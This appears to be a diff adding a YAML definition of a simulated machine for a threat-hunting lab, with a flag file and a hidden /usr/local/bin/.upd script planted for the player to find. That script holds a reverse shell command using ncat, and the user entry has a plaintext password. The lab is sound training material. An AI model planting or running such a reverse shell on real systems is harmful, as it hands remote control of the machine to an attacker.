@@ -1,0 +1,88 @@
+id: "machine-hunt01"
+name: "Threat Hunting Lab"
+hostname: hunt01
+os: linux
+interfaces:
+  - name: eth0
+    ip: "10.10.50.15"
+    netmask: "255.255.255.0"
+ports:
+  - number: 22
+    protocol: tcp
+    state: open
+    service: ssh
+  - number: 8080
+    protocol: tcp
+    state: open
+    service: http
+services: []
+filesystem:
+  type: directory
+  name: "/"
+  permissions:
+    owner: root
+    group: root
+    mode: "755"
+  children:
+    - type: directory
+      name: home
+      owner: root
+      group: root
+      mode: "755"
+      children:
+        - type: directory
+          name: hunter
+          owner: hunter
+          group: hunter
+          mode: "755"
+          children:
+            - type: file
+              name: "flag.txt"
+              content: "EICAR-like string found at /usr/local/bin/.upd. Clean it.\nCA{threat_flag}"
+              owner: hunter
+              group: hunter
+              mode: "644"
+    - type: directory
+      name: usr
+      owner: root
+      group: root
+      mode: "755"
+      children:
+        - type: directory
+          name: local
+          owner: root
+          group: root
+          mode: "755"
+          children:
+            - type: directory
+              name: bin
+              owner: root
+              group: root
+              mode: "755"
+              children:
+                - type: file
+                  name: ".upd"
+                  content: "#!/bin/sh\nncat 8.8.8.8 4444 -e /bin/sh\n"
+                  owner: root
+                  group: root
+                  mode: "755"
+users:
+  - username: analyst
+    uid: 1000
+    gid: 1000
+    homeDirectory: "/home/analyst"
+    shell: "/bin/bash"
+    password: hunter123
+    isSudo: false
+    groups:
+      - sudo
+    environment: {}
+databases: []
+firewallRules: []
+dns: []
+environment:
+  PATH: "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+installedApps:
+  - systemd
+  - sshd
+enforcePermissions: false
